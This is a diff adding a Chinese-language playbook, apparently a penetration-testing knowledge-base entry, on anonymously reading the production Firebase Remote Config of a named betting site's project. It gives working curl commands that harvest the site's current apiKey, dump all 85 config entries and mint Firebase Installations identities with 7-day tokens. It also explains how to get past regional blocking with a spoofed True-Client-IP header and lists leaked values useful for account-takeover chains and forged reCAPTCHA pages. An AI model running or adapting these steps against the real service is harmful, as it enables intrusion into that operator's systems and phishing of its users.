@@ -1,0 +1,92 @@
+# 1win Firebase 项目 win-cb047 Remote Config 零鉴权全量读取
+
+## 0. 一句话
+
+目标前端 SDUI 配置 JSON 明文下发 Firebase Web 配置（appId / apiKey / projectId）。该 apiKey **未配置 HTTP referrer / Origin 白名单**：任何第三方站点或脚本仅凭 apiKey + 任意随机 `appInstanceId` 即可调用 Firebase Remote Config REST，匿名拉取项目全部 **85 条生产配置**；同 key 还能匿名创建 Firebase Installations 身份并换取 **7 天 authToken**。边界：不能造号/登录/接管账号，读不到业务数据库。
+
+## 1. 前置条件
+
+- 零账号、零 Cookie、零 Authorization；
+- 可访问 `*.googleapis.com`；本机必须 `curl --noproxy '*'` 直连（走平台 mitm 代理会 TLS reset → 假阴性）；
+- 请求间隔 ≥2s，避免 Google 侧配额；
+- apiKey / appId 随构建轮换，**必须现取，不要抄死值**。
+
+## 2. 取 Firebase 配置（apiKey 来源）
+
+```bash
+UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36'
+curl -sS --noproxy '*' -A "$UA" \
+  'https://1win.com/api/web/v2/sdui/templates/by-types?h=978a09eb0def0500&country=IE&locale=en-001' \
+  -o sdui.json -w 'code=%{http_code} size=%{size_download}\n'
+# 期望 200 / ~432146B
+# （该接口受地区门禁；403 时先用源站直连 + True-Client-IP 绕过，见 kb#29499，或走 IPv6 干净出口）
+grep -o -E '"firebase"[^}]{0,400}' sdui.json
+# "firebase":{"appId":"1:466157994108:web:11021a5a875873c7ebc9f9","apiKey":"AIzaSy...","projectId":"win-cb047",
+#             "authDomain":"win-cb047.firebaseapp.com","storageBucket":"win-cb047.appspot.com","messagingSenderId":"466157994108"}
+```
+
+## 3. 主判据：匿名读全量 Remote Config
+
+```bash
+curl -sS --noproxy '*' -X POST \
+  "https://firebaseremoteconfig.googleapis.com/v1/projects/<projectId>/namespaces/firebase:fetch?key=<apiKey>" \
+  -H 'Content-Type: application/json' \
+  -d '{"appId":"<appId>","appInstanceId":"<随机UUID>","languageCode":"en"}' \
+  -o rc.json -w 'code=%{http_code} size=%{size_download}\n'
+# 命中：200 / ~5199B / state=UPDATE / entries=85
+# 若项目限制来源，应返回 401/403
+```
+
+判读：`entries` 为完整配置表；重点键包括注册/找回/风控开关真值、`captchaType`、隐私与合同条款 ruleId、支付供应商域、备用 APK 分发域、以及其它品牌的 reCAPTCHA siteKey。
+
+## 4. 无来源限制验证（配置缺陷定性）
+
+在同一请求上加：
+
+```
+Origin: https://evil.example
+Referer: https://evil.example/phish
+```
+
+仍返回 200 / 同一份 85 条配置（逐键一致）⇒ apiKey 未绑定 HTTP referrer / Origin 白名单，任意第三方站点可原样复用。
+
+## 5. 匿名创建 Firebase Installations 身份（影响面扩展）
+
+```bash
+curl -sS --noproxy '*' -X POST \
+  "https://firebaseinstallations.googleapis.com/v1/projects/<projectId>/installations" \
+  -H "X-Goog-Api-Key: <apiKey>" -H 'Content-Type: application/json' \
+  -d '{"appId":"<appId>","authVersion":"FIS_v2","fid":"<随机UUID>","sdkVersion":"w:0.6.0"}'
+# 命中：200 {"name":"projects/.../installations/<fid>","fid":"...","refreshToken":"...",
+#            "authToken":{"token":"eyJ...","expiresIn":"604800s"}}
+```
+
+注意：首次不带 `sdkVersion` 会返回 `400 INVALID_ARGUMENT`，这是**参数问题不是权限拒绝**；补 `sdkVersion:"w:0.6.0"` 即成功。
+
+## 6. 影响边界（必须如实标注）
+
+**成立：**
+1. 生产配置全量泄露：注册/找回/风控开关真值（是否需 OTP、是否需邮箱、紧急找回是否开放等）是评估注册接口防护与账号接管链的高价值情报；
+2. 多品牌 reCAPTCHA siteKey 明文泄露，可用于伪造对应品牌的验证页；证明同集团多品牌共用一套 Firebase 项目；
+3. apiKey 无来源限制时，可在任意域名内嵌脚本，以该项目身份无限创建 FIS 身份（7 天 token）。
+
+**不成立 / 已实测排除：**
+- 不能匿名造号：`accounts:signUp` → `400 ADMIN_ONLY_OPERATION`；
+- 不能密码登录：`signInWithPassword` → `400 PASSWORD_LOGIN_DISABLED`；
+- 不能第三方 IdP 登录：`signInWithIdp` → `400 OPERATION_NOT_ALLOWED`；
+- 读不到业务数据库：RTDB 三个候选域 `/.json` 全 404；Firestore (default) → 404「database does not exist」；Storage 三桶名 → 404。
+
+## 7. 判据（缺一不可）
+
+1. `firebase:fetch` 在**零凭据 + 随机 appInstanceId** 下返回 `200 + entries>0`；
+2. 外域 `Origin/Referer` 请求仍 `200` 且配置逐键一致（证明无来源限制）；
+3. 伪 key 必须返回 `400 API_KEY_INVALID`、伪项目必须 `403 PERMISSION_DENIED`（排除中间盒伪造）。
+
+## 8. 常见失败原因
+
+1. **走代理**：平台 mitm 代理对 Google APIs TLS reset → `code=000`，必须 `--noproxy '*'`；
+2. **抄死 apiKey/appId**：随构建轮换，必须每次从目标前端现取；
+3. **appInstanceId 复用**：可能命中缓存导致 entries 为空或不刷新，使用随机 UUID；
+4. **不带 sdkVersion 的 400**：是 `INVALID_ARGUMENT`，不要误判为无权限；
+5. **把 FIS 200 当成可造号**：FIS 只创建安装身份，不等于用户账号；必须做 `accounts:signUp` 阴性对照划清边界；
+6. **地区门禁挡住 apiKey 来源接口**：先解决页面 403（源站直连 + True-Client-IP，或 IPv6 干净出口），否则拿不到配置。
